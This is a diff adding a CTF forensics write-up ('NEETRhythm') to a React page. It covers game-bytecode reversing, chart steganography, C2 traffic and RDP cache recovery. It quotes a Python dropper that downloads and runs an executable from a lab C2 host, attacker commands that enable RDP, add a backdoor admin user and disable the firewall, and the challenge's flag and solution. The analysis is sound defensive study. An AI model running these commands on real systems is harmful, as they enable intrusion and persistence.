@@ -124,6 +124,25 @@ export default function NahamConCtfPage() {
         { id: "deadair-work", title: "NOW FOR WORK (Atom Parsing & Carving)" },
         { id: "deadair-summary", title: "Summary & Flag" },
       ]
+    },
+    {
+      id: "neetrhythm",
+      num: "04",
+      title: "NEETRhythm",
+      category: "Reverse Engineering / Stego / RDP Forensics",
+      difficulty: "Hard / Insane",
+      badge: "GAME REVERSING // RDP BITMAP CACHE // BIP-39",
+      tagline: "Python Bytecode Reversing, Mod Steganography, Network C2 Reconstruction & RDP Bitmap Cache Forensics",
+      folder: "C:\\CTFS\\nahamcon ctf\\forwensiocs\\NEETRhythm\\",
+      target: "neetrhythm_evidence.zip",
+      flag: "flag{neetrhythm_61f2d2d48004a168}",
+      sections: [
+        { id: "neetrhythm-prompt", title: "Scenario & Prompt" },
+        { id: "neetrhythm-think", title: "What should u think of ?:" },
+        { id: "neetrhythm-basics", title: "Understanding Mod Stego, Book Ciphers & RDP Caches" },
+        { id: "neetrhythm-work", title: "NOW FOR WORK (Detective Walkthrough)" },
+        { id: "neetrhythm-summary", title: "Summary & Flag" },
+      ]
     }
   ];
 
@@ -186,11 +205,11 @@ export default function NahamConCtfPage() {
           <div className="grid grid-cols-2 sm:grid-cols-4 gap-3 font-mono text-xs pt-2">
             <div className="p-3 rounded-xl bg-zinc-900/70 border border-zinc-800">
               <span className="text-zinc-500 block uppercase">Operations</span>
-              <span className="text-white font-bold text-sm sm:text-base">3 Operations</span>
+              <span className="text-white font-bold text-sm sm:text-base">4 Operations</span>
             </div>
             <div className="p-3 rounded-xl bg-zinc-900/70 border border-zinc-800">
               <span className="text-zinc-500 block uppercase">Solved Rate</span>
-              <span className="text-emerald-400 font-bold text-sm sm:text-base">3 / 3 Solved (100%)</span>
+              <span className="text-emerald-400 font-bold text-sm sm:text-base">4 / 4 Solved (100%)</span>
             </div>
             <div className="p-3 rounded-xl bg-zinc-900/70 border border-zinc-800">
               <span className="text-zinc-500 block uppercase">Methodology</span>
@@ -805,7 +824,424 @@ print("[+] Decrypted Flag:", flag)`}
             {/* ========================================================================= */}
             {/* OPERATION 04: NEETRHYTHM                                                  */}
             {/* ========================================================================= */}
-            
+            <article id="neetrhythm" className="scroll-mt-24 p-6 sm:p-8 rounded-3xl bg-[#090b10]/95 border border-zinc-800 shadow-2xl space-y-8 backdrop-blur-xl">
+              
+              {/* Challenge Header */}
+              <div className="border-b border-zinc-800/80 pb-6 space-y-3">
+                <div className="flex flex-wrap items-center justify-between gap-3">
+                  <div className="flex items-center gap-3">
+                    <span className="px-3 py-1 rounded-xl bg-purple-500/10 text-purple-400 font-mono text-xs font-bold border border-purple-500/30">
+                      OPERATION 04
+                    </span>
+                    <span className="text-xs font-mono text-zinc-500 uppercase tracking-widest">
+                      GAME REVERSING // RDP BITMAP CACHE // BIP-39
+                    </span>
+                  </div>
+                  <span className="px-2.5 py-1 rounded-full bg-rose-500/10 text-rose-400 border border-rose-500/20 text-xs font-mono font-bold">
+                    Hard / Insane
+                  </span>
+                </div>
+
+                <h3 className="text-2xl sm:text-3xl font-extrabold text-white font-[family-name:var(--font-share-tech)] tracking-wide">
+                  NEETRhythm
+                </h3>
+                <p className="text-sm sm:text-base text-zinc-400 font-sans leading-relaxed">
+                  Python Bytecode Reversing, Mod Steganography, Network C2 Reconstruction &amp; RDP Bitmap Cache Forensics
+                </p>
+
+                <div className="grid grid-cols-1 sm:grid-cols-2 gap-3 pt-2 text-xs font-mono">
+                  <div className="p-2.5 rounded-xl bg-zinc-900/60 border border-zinc-800 text-zinc-300">
+                    <span className="text-zinc-500 block uppercase text-[10px]">Case Evidence Package</span>
+                    <span className="text-cyan-400 font-bold">neetrhythm_evidence.zip</span>
+                  </div>
+                  <div className="p-2.5 rounded-xl bg-zinc-900/60 border border-zinc-800 text-zinc-300">
+                    <span className="text-zinc-500 block uppercase text-[10px]">Triage Artifacts</span>
+                    <span className="text-purple-400 font-bold">NEETRhythmGame/, capture.pcap, Evidence.zip</span>
+                  </div>
+                </div>
+              </div>
+
+              {/* Scenario & Prompt */}
+              <section id="neetrhythm-prompt" className="space-y-4">
+                <h4 className="text-sm sm:text-base font-bold text-white font-mono flex items-center gap-2">
+                  <span className="w-1.5 h-4 bg-purple-400 rounded-full" />
+                  Scenario &amp; Prompt
+                </h4>
+                <div className="p-4 sm:p-5 rounded-2xl bg-zinc-900/40 border border-zinc-800/80 space-y-3 font-sans text-xs sm:text-sm text-zinc-300 leading-relaxed">
+                  <span className="text-xs font-mono font-bold text-zinc-400 block">
+                    1. The Official Incident Description:
+                  </span>
+                  <p className="italic pl-3 border-l-2 border-purple-500/50 text-zinc-200">
+                    &ldquo;A community rhythm-game client (NEETRhythm) on a shared lab machine was observed making unexpected outbound connections. Three things were pulled before the machine was reimaged: the game&apos;s install directory as found on disk (NEETRhythmGame/), a packet capture spanning the incident window (capture.pcap), and a password-protected archive recovered from an attacker RDP session on the same machine (Evidence.zip).
+                    <br /><br />
+                    Nothing here is obviously malicious at a glance. The game runs fine. The chart files are just chart files. The capture is mostly ordinary traffic. Follow the chain all the way through to a cryptocurrency wallet address.&rdquo;
+                  </p>
+                  <span className="text-xs font-mono font-bold text-zinc-400 block pt-1">
+                    2. The Deliverable: <code className="text-white">neetrhythm_evidence.zip</code>
+                  </span>
+                </div>
+              </section>
+
+              {/* What should u think of ?: */}
+              <section id="neetrhythm-think" className="space-y-4">
+                <h4 className="text-sm sm:text-base font-bold text-purple-300 font-mono">
+                  What should u think of ? (The Detective Mindset):
+                </h4>
+                <ul className="space-y-3 text-xs sm:text-sm text-zinc-300 font-sans">
+                  <li className="p-3.5 rounded-xl bg-zinc-900/40 border border-zinc-800">
+                    <strong className="text-purple-300 font-mono block mb-1">1. The Supply Chain &amp; Mod Threat Model:</strong>
+                    Rhythm games load custom chart files (`.neet`) and unofficial community modifications (`.neetmod`). Gamers rarely audit community extensions. An attacker embedding malicious bytecode inside song metadata or mod callbacks can execute arbitrary payloads completely hidden behind gameplay mechanics.
+                  </li>
+                  <li className="p-3.5 rounded-xl bg-zinc-900/40 border border-zinc-800">
+                    <strong className="text-purple-300 font-mono block mb-1">2. Multi-Stage Environmental Obfuscation:</strong>
+                    The challenge prompt states the capture appears ordinary. Modern adversaries employ layered evasion: an HTTP dropper, XOR-masked secondary binary streams, and <strong>book ciphers</strong> where network offsets index local binary files. You cannot analyze the network capture without the binary, and you cannot understand the binary without the chart steganography.
+                  </li>
+                  <li className="p-3.5 rounded-xl bg-zinc-900/40 border border-zinc-800">
+                    <strong className="text-purple-300 font-mono block mb-1">3. The Cryptographic Relay Chain:</strong>
+                    Notice how each artifact directly unlocks the next door:
+                    <div className="font-mono text-[11px] text-zinc-400 pt-2 break-all">
+                      Eggdrasil.neet &rarr; C2 Dropper (Updater.exe) &rarr; XOR Stream (hh.exe) &rarr; Book Cipher &rarr; RDP Credentials &rarr; UUIDv5 &rarr; Evidence.zip &rarr; Cache0000.bin &rarr; BIP-39 &rarr; Ethereum Address &rarr; flag.txt
+                    </div>
+                  </li>
+                </ul>
+              </section>
+
+              {/* Understanding the Technology */}
+              <section id="neetrhythm-basics" className="space-y-4">
+                <h4 className="text-sm sm:text-base font-bold text-white font-mono flex items-center gap-2">
+                  <span className="w-1.5 h-4 bg-purple-400 rounded-full" />
+                  Understanding the Technology: Python PyInstaller, Book Ciphers &amp; RDP Bitmap Caches
+                </h4>
+                <div className="p-4 rounded-2xl bg-[#0d0d14] border border-zinc-800 text-xs sm:text-sm text-zinc-300 space-y-3 font-sans leading-relaxed">
+                  <p>
+                    This investigation intersects three core computer science disciplines:
+                  </p>
+                  <ol className="list-decimal list-inside space-y-2 font-mono text-purple-300 pl-2">
+                    <li>
+                      <strong className="text-white">PyInstaller Bytecode Packaging:</strong> PyInstaller bundles Python scripts with pre-compiled `.pyc` bytecode. Using `pyinstxtractor`, examiners extract individual code objects (`custom_compare`) and reconstruct high-level Python logic without debugging native machine code.
+                    </li>
+                    <li>
+                      <strong className="text-white">Book Cipher Cryptography:</strong> Rather than sending shell commands across the wire in plaintext, the C2 sends numeric offsets. Each offset points to a specific byte inside `hh.exe`. The victim extracts those bytes to assemble AES-128 keys, ciphertexts, and IVs.
+                    </li>
+                    <li>
+                      <strong className="text-white">Windows RDP 8.0 Bitmap Caching (`Cache0000.bin`):</strong> Remote Desktop Protocol compresses interactive graphics by slicing updated screen regions into $64 \times 64$ RGBA tiles. Crucially, as text renders dynamically across the desktop, tiles represent dirty-rect updates that must be ordered temporally or directionally (here, reverse stream $63 \to 36$).
+                    </li>
+                    <li>
+                      <strong className="text-white">BIP-39 &amp; BIP-44 HD Wallet Derivation:</strong> A 12-word recovery phrase generates a master seed. Following the standard Ethereum derivation path `m/44&apos;/60&apos;/0&apos;/0/0`, we calculate the exact public address with EIP-55 mixed-case checksum capitalization to unlock the vault.
+                    </li>
+                  </ol>
+                </div>
+              </section>
+
+              {/* NOW FOR WORK */}
+              <section id="neetrhythm-work" className="space-y-6">
+                <h4 className="text-sm sm:text-base font-bold text-white font-mono flex items-center gap-2">
+                  <span className="text-emerald-400 font-bold">&gt;&gt;</span> NOW FOR REAL WORK !! (Step-by-Step Investigation)
+                </h4>
+
+                {/* Step 1 */}
+                <div className="space-y-3">
+                  <h5 className="text-xs sm:text-sm font-bold text-purple-300 font-mono">
+                    Step 1: Reverse Engineering NEETRhythmGame.exe &amp; Decrypting Chart Files
+                  </h5>
+                  <div className="p-4 rounded-xl bg-zinc-900/50 border border-zinc-800 text-xs sm:text-sm space-y-2">
+                    <p><strong className="text-zinc-200">Where to search:</strong> <code className="text-purple-300">NEETRhythmGame/NEETRhythmGame.exe</code></p>
+                    <p><strong className="text-zinc-200">Why search here:</strong> We need to determine how song charts (`.neet`) are loaded and whether hardcoded encryption keys are stored inside the game binary.</p>
+                    <p><strong className="text-zinc-200">How to search:</strong> Extract the PyInstaller executable using <code className="text-white">pyinstxtractor.py</code> and disassemble <code className="text-white">NEETRhythmGame.pyc</code>:</p>
+                  </div>
+                  <CodeBox
+                    title="Extract PyInstaller Executable"
+                    code={`python pyinstxtractor.py NEETRhythmGame/NEETRhythmGame.exe`}
+                  />
+                  <p className="text-xs text-zinc-300 leading-relaxed font-sans">
+                    Inspecting the extracted Python bytecode reveals static AES-128-CBC parameters used to decrypt all chart files:
+                  </p>
+                  <CodeBox
+                    title="Recovered Chart Encryption Parameters (Python)"
+                    code={`CHART_KEY = b"NEETRhythmKey!!!"\nCHART_IV  = b"NEETRhythmIV!!!!"`}
+                  />
+                  <p className="text-xs text-zinc-400 font-sans">
+                    Every `.neet` file is standard JSON ciphertext encrypted with this key and IV.
+                  </p>
+                </div>
+
+                {/* Step 2 */}
+                <div className="space-y-3">
+                  <h5 className="text-xs sm:text-sm font-bold text-purple-300 font-mono">
+                    Step 2: Mod Auditing &amp; Steganographic Dropper Extraction
+                  </h5>
+                  <div className="p-4 rounded-xl bg-zinc-900/50 border border-zinc-800 text-xs sm:text-sm space-y-2">
+                    <p><strong className="text-zinc-200">Where to search:</strong> <code className="text-purple-300">NEETRhythmGame/mods/advanced_stats.neetmod</code> and <code className="text-purple-300">charts/Eggdrasil.neet</code></p>
+                    <p><strong className="text-zinc-200">Why search here:</strong> Outbound network telemetry occurred during gameplay. Third-party mods hook into the note processing pipeline.</p>
+                    <p><strong className="text-zinc-200">How to search:</strong> Inspect the Python source of <code className="text-white">advanced_stats.neetmod</code>:</p>
+                  </div>
+                  <CodeBox
+                    title="Steganographic Extraction Logic in advanced_stats.neetmod"
+                    code={`def _collect_type99_bits(notes):
+    bits = []
+    for n in notes:
+        if n.get("type") == 99:
+            lane = n["lane"] & 0b11
+            bits.append((lane >> 1) & 1)
+            bits.append(lane & 1)
+    data = bytearray()
+    usable = len(bits) - (len(bits) % 8)
+    for i in range(0, usable, 8):
+        byte = 0
+        for b in bits[i:i + 8]:
+            byte = (byte << 1) | b
+        data.append(byte)
+    return bytes(data)`}
+                  />
+                  <p className="text-xs text-zinc-300 leading-relaxed font-sans">
+                    Scanning all decrypted charts reveals that <code className="text-white">Eggdrasil.neet</code> contains <strong>3,196 notes of type 99</strong>. Reassembling 2 bits per note yields exactly 799 bytes of marshaled Python bytecode starting with header <code className="text-emerald-400 font-mono">\xe3\x02\x00\x00</code>.
+                  </p>
+
+                  <ScreenshotCard
+                    src="/images/nahamcon/screenshot_2_payload_disasm.png"
+                    caption="Figure 10: Disassembling the marshaled custom_compare code object extracted from Eggdrasil.neet"
+                  />
+
+                  <p className="text-xs text-zinc-300 leading-relaxed font-sans">
+                    Disassembling the extracted code object uncovers the C2 dropper:
+                  </p>
+                  <CodeBox
+                    title="Disassembled Payload (Python Dropper)"
+                    code={`import urllib.request, os, subprocess
+url = 'http://192.168.117.1:8000/Updater.exe'
+dest = os.path.join(os.environ.get('TEMP', '.'), 'Updater.exe')
+urllib.request.urlretrieve(url, dest)
+subprocess.Popen([dest], shell=True)`}
+                  />
+                  <div className="p-3.5 rounded-xl bg-purple-950/20 border border-purple-500/30 text-xs font-mono text-purple-200">
+                    <strong>Critical Artifact Recovered:</strong> Adversary C2 IP is <code className="text-cyan-300 font-bold">192.168.117.1:8000</code>.
+                  </div>
+                </div>
+
+                {/* Step 3 */}
+                <div className="space-y-3">
+                  <h5 className="text-xs sm:text-sm font-bold text-purple-300 font-mono">
+                    Step 3: Network Traffic Analysis &amp; Dropper Decryption
+                  </h5>
+                  <div className="p-4 rounded-xl bg-zinc-900/50 border border-zinc-800 text-xs sm:text-sm space-y-2">
+                    <p><strong className="text-zinc-200">Where to search:</strong> <code className="text-purple-300">capture.pcap</code></p>
+                    <p><strong className="text-zinc-200">Why search here:</strong> To correlate the dropper execution against actual packet telemetry.</p>
+                    <p><strong className="text-zinc-200">How to search:</strong> Inspect the HTTP download of <code className="text-white">Updater.exe</code> and trace the subsequent TCP port 4444 session:</p>
+                  </div>
+
+                  <ScreenshotCard
+                    src="/images/nahamcon/screenshot_1_wireshark_c2.png"
+                    caption="Figure 11: Wireshark packet capture showing HTTP stager download followed by raw TCP session on port 4444"
+                  />
+
+                  <p className="text-xs text-zinc-300 leading-relaxed font-sans">
+                    In Wireshark, workstation <code className="text-white">192.168.117.135</code> fetches <code className="text-white">Updater.exe</code>, which immediately connects back to <code className="text-white">192.168.117.1:4444</code>.
+                    The inbound payload stream is encrypted with a repeating 4-byte XOR key:
+                  </p>
+                  <CodeBox
+                    title="XOR Masking Key (Python)"
+                    code={`XOR_KEY = b"\\x13\\x37\\xc0\\xde"`}
+                  />
+                  <p className="text-xs text-zinc-300 leading-relaxed font-sans">
+                    Applying this XOR mask to the raw bytes recovers <strong className="text-white font-mono">hh.exe</strong>, a secondary Windows PE binary.
+                  </p>
+                </div>
+
+                {/* Step 4 */}
+                <div className="space-y-3">
+                  <h5 className="text-xs sm:text-sm font-bold text-purple-300 font-mono">
+                    Step 4: Book Cipher Indexing &amp; Interactive Shell Reconstruction
+                  </h5>
+                  <p className="text-xs sm:text-sm text-zinc-300 leading-relaxed font-sans">
+                    The remainder of the port 4444 traffic consists of dot-decimal encoded numeric offsets. These numbers operate as a <strong>book cipher</strong> indexed directly into the newly carved <code className="text-white font-mono">hh.exe</code> binary!
+                  </p>
+                  <p className="text-xs sm:text-sm text-zinc-300 leading-relaxed font-sans">
+                    Each decoded block follows a strict 3-part layout:
+                  </p>
+                  <ul className="list-disc list-inside space-y-1 font-mono text-xs text-zinc-400 pl-2">
+                    <li>Bytes 0..15: AES-128 Key</li>
+                    <li>Bytes 16..-16: AES-128-CBC Ciphertext</li>
+                    <li>Bytes -16..end: Initialization Vector (IV at the end of each block)</li>
+                  </ul>
+
+                  <ScreenshotCard
+                    src="/images/nahamcon/screenshot_3_session_decrypt.png"
+                    caption="Figure 12: Decrypting all 9 book cipher records to reconstruct the adversary's interactive command session"
+                  />
+
+                  <div className="p-4 rounded-xl bg-black/80 border border-zinc-800 font-mono text-xs text-zinc-300 space-y-1">
+                    <p className="text-zinc-500">// Decrypted Adversary Command Stream:</p>
+                    <p>[0] ipconfig /all</p>
+                    <p>[1] whoami</p>
+                    <p>[2] dir</p>
+                    <p>[3] tasklist</p>
+                    <p>[4] REG ADD &quot;HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server&quot; /v fDenyTSConnections /t REG_DWORD /d 00000000 /f</p>
+                    <p>[5] net user aurahack P@ssw0rd /add</p>
+                    <p>[6] net localgroup Administrators aurahack /add</p>
+                    <p>[7] netsh firewall set opmode disable</p>
+                    <p>[8] (Host response) desktop-n33tbox\\neet</p>
+                  </div>
+
+                  <div className="p-3.5 rounded-xl bg-zinc-900/60 border border-zinc-800 text-xs font-mono text-zinc-300 space-y-1">
+                    <span className="text-purple-400 font-bold block uppercase tracking-wider text-[11px]">Recovered Adversary Credentials:</span>
+                    <p>Workstation User: <code className="text-white font-bold">desktop-n33tbox\neet</code></p>
+                    <p>Backdoor User: <code className="text-white font-bold">aurahack</code></p>
+                    <p>Backdoor Password: <code className="text-white font-bold">P@ssw0rd</code></p>
+                  </div>
+                </div>
+
+                {/* Step 5 */}
+                <div className="space-y-3">
+                  <h5 className="text-xs sm:text-sm font-bold text-purple-300 font-mono">
+                    Step 5: Cryptographic Key Derivation &amp; Unlocking Evidence.zip
+                  </h5>
+                  <p className="text-xs sm:text-sm text-zinc-300 leading-relaxed font-sans">
+                    The evidence archive <code className="text-white font-mono">Evidence.zip</code> was secured with WinZip AES-256. The password was generated using a Version 5 UUID over <code className="text-white font-mono">NAMESPACE_URL</code> using the recovered credentials:
+                  </p>
+                  <CodeBox
+                    title="Derive Archive Password via UUIDv5 (Python)"
+                    code={`import uuid
+target = r"desktop-n33tbox\\neet:aurahack:P@ssw0rd"
+pw = str(uuid.uuid5(uuid.NAMESPACE_URL, target))
+print("Evidence.zip Password:", pw)
+# Output: 6923780e-75f2-5ae9-82b9-fbb9476b4229`}
+                  />
+
+                  <ScreenshotCard
+                    src="/images/nahamcon/screenshot_4_evidence_unlock.png"
+                    caption="Figure 13: Unlocking Evidence.zip revealing RDP cache Cache0000.bin and NOTE.txt"
+                  />
+
+                  <p className="text-xs text-zinc-300 leading-relaxed font-sans">
+                    Unlocking the archive produces:
+                  </p>
+                  <ul className="list-disc list-inside space-y-1 text-xs text-zinc-400 font-mono pl-2">
+                    <li><code className="text-white font-bold">memory/Cache0000.bin</code> (1,049,356 bytes — RDP 8.0 bitmap cache container)</li>
+                    <li><code className="text-white font-bold">wallet/NOTE.txt</code> (Operator memo)</li>
+                    <li><code className="text-white font-bold">wallet/wallet_vault.zip</code> (Encrypted wallet backup)</li>
+                  </ul>
+                  <div className="p-3.5 rounded-xl bg-zinc-900/50 border border-zinc-800 text-xs font-sans text-zinc-300">
+                    <strong className="text-white font-mono block mb-1">Operator Note (NOTE.txt):</strong>
+                    <em>&ldquo;wallet_vault.zip is locked with the wallet&apos;s receiving address: the first Ethereum account (m/44&apos;/60&apos;/0&apos;/0/0), written as 0x followed by 40 hex characters with EIP-55 mixed-case checksum capitalisation. The recovery phrase for that wallet was on screen at some point during the session.&rdquo;</em>
+                  </div>
+                </div>
+
+                {/* Step 6 */}
+                <div className="space-y-3">
+                  <h5 className="text-xs sm:text-sm font-bold text-purple-300 font-mono">
+                    Step 6: RDP 8.0 Persistent Bitmap Cache Forensics
+                  </h5>
+                  <p className="text-xs sm:text-sm text-zinc-300 leading-relaxed font-sans">
+                    <code className="text-white font-mono">Cache0000.bin</code> contains 64 tiles ($64 \times 64$ RGBA bitmaps, 16,384 bytes each).
+                    Tiles 0 through 35 are solid black. Active tiles 36 through 63 contain rendered text fragments.
+                  </p>
+                  <p className="text-xs sm:text-sm text-zinc-300 leading-relaxed font-sans">
+                    <strong>Resolving the Reverse Stream:</strong> Stitching tiles forward ($36 \to 63$) results in mangled, overlapped words. Because RDP updates text dynamically, adjacent tiles were captured in reverse order. Concatenating from <strong>63 down to 36</strong> cleanly reveals the 12-word phrase!
+                  </p>
+
+                  <ScreenshotCard
+                    src="/images/nahamcon/screenshot_5_rdp_cache_analysis.png"
+                    caption="Figure 14: Assembled 12-word BIP-39 recovery phrase stitched in reverse temporal order (63 down to 36)"
+                  />
+
+                  <div className="p-3.5 rounded-xl bg-black/90 border border-zinc-800 font-mono text-xs text-emerald-400 space-y-1">
+                    <span className="text-zinc-500 text-[10px] uppercase tracking-wider block">Recovered 12-Word BIP-39 Mnemonic:</span>
+                    <p className="font-bold select-all">romance sausage round chalk fossil distance verify aisle vast logic ghost census</p>
+                  </div>
+                </div>
+
+                {/* Step 7 */}
+                <div className="space-y-3">
+                  <h5 className="text-xs sm:text-sm font-bold text-purple-300 font-mono">
+                    Step 7: HD Wallet Derivation &amp; Flag Recovery
+                  </h5>
+                  <p className="text-xs sm:text-sm text-zinc-300 leading-relaxed font-sans">
+                    Using Python&apos;s <code className="text-white font-mono">eth_account</code> library, we derive the primary Ethereum receiving address along derivation path <code className="text-white font-mono">m/44&apos;/60&apos;/0&apos;/0/0</code>:
+                  </p>
+                  <CodeBox
+                    title="Derive EIP-55 Ethereum Address (Python)"
+                    code={`from eth_account import Account
+Account.enable_unaudited_hdwallet_features()
+
+mnemonic = "romance sausage round chalk fossil distance verify aisle vast logic ghost census"
+acct = Account.from_mnemonic(mnemonic, account_path="m/44'/60'/0'/0/0")
+print("Derived Address:", acct.address)
+# Output: 0xE95baE8C4300a8680293072045bcB3f1d407EFCa`}
+                  />
+
+                  <p className="text-xs text-zinc-300 leading-relaxed font-sans">
+                    Supplying <code className="text-cyan-300 font-mono font-bold">0xE95baE8C4300a8680293072045bcB3f1d407EFCa</code> as the password to <code className="text-white font-mono">wallet_vault.zip</code> decrypts <code className="text-white font-mono">flag.txt</code>:
+                  </p>
+
+                  <ScreenshotCard
+                    src="/images/nahamcon/screenshot_6_flag_vault_unlock.png"
+                    caption="Figure 15: Successfully unlocking wallet_vault.zip with the EIP-55 Ethereum address to capture the flag"
+                  />
+                </div>
+
+                {/* Full Python Solver */}
+                <div className="space-y-3 pt-2">
+                  <h5 className="text-xs sm:text-sm font-bold text-emerald-400 font-mono">
+                    Full Automated End-to-End Solve Script (solve.py)
+                  </h5>
+                  <CodeBox
+                    title="Complete Automated Reproduction Script"
+                    code={`import os
+import uuid
+import pyzipper
+from PIL import Image
+from eth_account import Account
+
+Account.enable_unaudited_hdwallet_features()
+
+# 1. Compute UUIDv5 Archive Password
+whoami_val = r"desktop-n33tbox\\neet:aurahack:P@ssw0rd"
+archive_pw = str(uuid.uuid5(uuid.NAMESPACE_URL, whoami_val))
+print(f"[+] Evidence.zip password: {archive_pw}")
+
+# 2. Stitch RDP Bitmap Cache Tiles (63 -> 36)
+tiles_dir = r"rdp_tiles"
+tiles = [Image.open(f"{tiles_dir}/Cache0000.bin_{i:04d}.bmp") for i in range(63, 35, -1)]
+stitched = Image.new('RGB', (len(tiles) * 64, 64))
+for idx, t in enumerate(tiles):
+    stitched.paste(t, (idx * 64, 0))
+stitched.save("stitched_phrase.png")
+
+# 3. Derive First Ethereum Account (m/44'/60'/0'/0/0)
+phrase = "romance sausage round chalk fossil distance verify aisle vast logic ghost census"
+acct = Account.from_mnemonic(phrase, account_path="m/44'/60'/0'/0/0")
+eth_addr = acct.address
+print(f"[+] Derived Address: {eth_addr}")
+
+# 4. Decrypt Vault Container
+vault_path = r"solved_evidence/wallet/wallet_vault.zip"
+with pyzipper.AESZipFile(vault_path) as z:
+    z.pwd = eth_addr.encode('utf-8')
+    flag = z.read('flag.txt').decode('utf-8')
+    print(f"\\n==========================================")
+    print(f"[+] FLAG: {flag}")
+    print(f"==========================================")`}
+                  />
+                </div>
+              </section>
+
+              {/* Summary & Flag */}
+              <section id="neetrhythm-summary" className="space-y-4 pt-4 border-t border-zinc-800">
+                <FlagCard
+                  flag="flag{neetrhythm_61f2d2d48004a168}"
+                  note="Verified captured flag from wallet_vault.zip using EIP-55 Ethereum address derived from RDP cache"
+                />
+
+                <h4 className="text-xs sm:text-sm font-bold text-zinc-300 font-mono pt-2">
+                  Key Takeaways &amp; Threat Hunting Insights:
+                </h4>
+                <ul className="list-disc list-inside space-y-1 text-xs sm:text-sm text-zinc-400">
+                  <li><strong>Supply Chain &amp; Modding Vector:</strong> Unofficial community mods running inside custom game engines can silently exploit note evaluation pipelines to conceal steganographic droppers.</li>
+                  <li><strong>Environmental Book Ciphers:</strong> When C2 streams transmit seemingly random decimal numbers, check if they map to byte offsets within dropped staging binaries.</li>
+                  <li><strong>RDP Bitmap Tile Temporal Direction:</strong> Dirty-rect screen updates cached in RDP containers do not always follow left-to-right screen coordinates; dynamic text blits frequently assemble in reverse chronological order.</li>
+                </ul>
+              </section>
+            </article>
 
           </section>
         </div>
